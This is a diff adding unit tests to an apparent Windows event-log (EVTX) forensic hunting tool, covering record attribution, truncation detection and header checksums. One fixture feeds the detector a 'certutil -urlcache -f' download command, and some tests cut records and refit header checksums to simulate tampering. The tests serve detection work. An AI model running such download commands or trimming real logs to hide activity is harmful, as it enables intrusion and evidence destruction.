@@ -118,6 +118,68 @@ class Time(TempDir):
         self.assertEqual(stats[0].time_mismatches, [])
 
 
+def header_fix(b: bytearray) -> None:
+    struct.pack_into("<I", b, 0x7C, zlib.crc32(bytes(b[:0x78])) & 0xFFFFFFFF)
+
+
+class ReviewFixes(TempDir):
+    """Fixes from the independent review of units 01-04."""
+
+    def test_folded_evidence_names_the_file_of_each_record(self):
+        ev = Ev(10, T0, 4688, data={"CommandLine": "certutil -urlcache -f http://x/t", "SubjectUserName": "a"})
+        a = self.write([ev], name="Security.evtx")
+        (self.dir / "copy").mkdir()
+        b = self.dir / "copy" / "Security.evtx"
+        write_evtx(b, [ev])
+        findings, _ = hunt([a, b], load_builtin())
+        f = next(f for f in findings if f.rule_id == "lolbin-certutil-download")
+        self.assertEqual(f.count, 2)
+        self.assertEqual(f.record_files, [str(a), str(b)])
+        for path, off, rid in zip(f.record_files, f.record_offsets, f.record_ids):
+            raw = Path(path).read_bytes()
+            self.assertEqual(struct.unpack_from("<Q", raw, off + 8)[0], rid)
+
+    def test_one_record_claiming_forwarded_events_is_still_checked(self):
+        path = self.write([Ev(i, T0 + timedelta(seconds=i), 4624, data={"TargetUserName": "u"}) for i in range(1, 4)]
+                          + [Ev(4, T0, 4624, channel="ForwardedEvents", data={"TargetUserName": "u"})])
+        b = bytearray(path.read_bytes())
+        struct.pack_into("<Q", b, records(b)[3] + 16, 0x01DD000000000000)
+        recrc(b)
+        path.write_bytes(bytes(b))
+        _, stats = hunt([path], load_builtin())
+        self.assertEqual(stats[0].time_mismatches, [4])
+
+    def test_records_cut_from_the_end_with_the_header_fixed_up(self):
+        events = [Ev(i, T0 + timedelta(seconds=i), 4688, data={"CommandLine": f"cmd /c echo {i}", "SubjectUserName": "u" * 60})
+                  for i in range(1, 500)]
+        raw = bytearray(self.write(events).read_bytes())
+        chunks = struct.unpack_from("<H", raw, 0x2A)[0]
+        self.assertGreaterEqual(chunks, 3)
+        cut = bytearray(raw[:0x1000 + 2 * 0x10000])               # drop the last chunk ...
+        struct.pack_into("<H", cut, 0x2A, 2)                      # ... and lower the chunk count to match
+        header_fix(cut)
+        path = self.dir / "cut.evtx"
+        path.write_bytes(bytes(cut))
+        findings, stats = hunt([path], load_builtin())
+        st = stats[0]
+        self.assertEqual(st.bad_checksums, [])
+        self.assertEqual(len(st.truncated), 1)
+        self.assertIn("next record id is 500", st.truncated[0])
+        self.assertIn("log-truncated", {f.rule_id for f in findings})
+
+    def test_a_dirty_header_that_lags_behind_is_not_truncation(self):
+        events = [Ev(i, T0 + timedelta(seconds=i), 4624, data={"TargetUserName": "u"}) for i in range(1, 50)]
+        b = bytearray(self.write(events).read_bytes())
+        struct.pack_into("<I", b, 0x78, 1)                        # dirty: Windows had not flushed the header ...
+        struct.pack_into("<Q", b, 0x18, 20)                       # ... so its next record id is behind the records
+        header_fix(b)
+        path = self.dir / "live.evtx"
+        path.write_bytes(bytes(b))
+        _, stats = hunt([path], load_builtin())
+        self.assertEqual(stats[0].truncated, [])
+        self.assertTrue(stats[0].intact)
+
+
 class Damaged(TempDir):
     """A damaged log gives what can be read plus a named problem, never a silent clean result."""
 
@@ -135,8 +197,10 @@ class Damaged(TempDir):
         st = stats[0]
         self.assertGreater(st.events, 0)
         chunks = struct.unpack_from("<H", raw, 0x2A)[0]
-        self.assertEqual(st.truncated, ["chunk 1 cut short: the file ends 3000 bytes into it",
-                                        f"the header lists {chunks} chunks, the file holds 2"])
+        self.assertEqual(st.truncated[:2], ["chunk 1 cut short: the file ends 3000 bytes into it",
+                                            f"the header lists {chunks} chunks, the file holds 2"])
+        self.assertEqual(len(st.truncated), 3)
+        self.assertIn("are missing from the end", st.truncated[2])  # and the header's next record id agrees
         self.assertFalse(st.intact)
         self.assertIn("log-truncated", {f.rule_id for f in findings})
 
